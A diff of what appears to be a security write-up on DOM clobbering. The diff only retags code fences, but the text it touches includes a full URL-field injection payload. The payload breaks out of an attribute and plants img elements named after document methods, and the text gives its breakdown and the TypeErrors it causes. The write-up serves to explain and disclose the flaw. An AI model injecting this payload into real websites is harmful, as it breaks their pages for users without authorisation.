@@ -45,7 +45,7 @@ and `>` to escape attribute context.
 Browser exposes named elements as `document` properties (legacy DOM
 named-access):
 
-```
+```text
 document["constructor"]    // normally Function; clobbered → HTMLImageElement
 document["getElementById"] // normally function; clobbered → HTMLImageElement
 ```
@@ -55,13 +55,13 @@ Applies to any element with `name` matching: `<img>`, `<a>`, `<form>`,
 
 ### URL Field Injection Payload
 
-```
+```text
 https://xyz.com"><img src=x name='constructor' /><img src=x name='adoptNode' /><img src=x name='importNode' /><img src=x name='getElementById' /><img src=x name='getElementsByTagName' /><img src=x name='createElementNS' /><img src=x name='createEvent' /><img src=x name='createRange' /><img src=x name='createNodeIterator' /><img src=x name='querySelector' /><img src=x name='normalize' /><img src=x name='valueOf' />
 ```
 
 Breakdown:
 
-```
+```text
 https://xyz.com">          # Valid URL prefix; " escapes attribute, > ends tag
 <img src=x name='constructor' />          # Clobbers document.constructor
 <img src=x name='adoptNode' />            # Clobbers document.adoptNode()
@@ -79,7 +79,7 @@ https://xyz.com">          # Valid URL prefix; " escapes attribute, > ends tag
 
 ### Resulting Runtime Error
 
-```
+```text
 TypeError: document.getElementById is not a function
 TypeError: document.querySelector is not a function
 TypeError: document.constructor is not a function
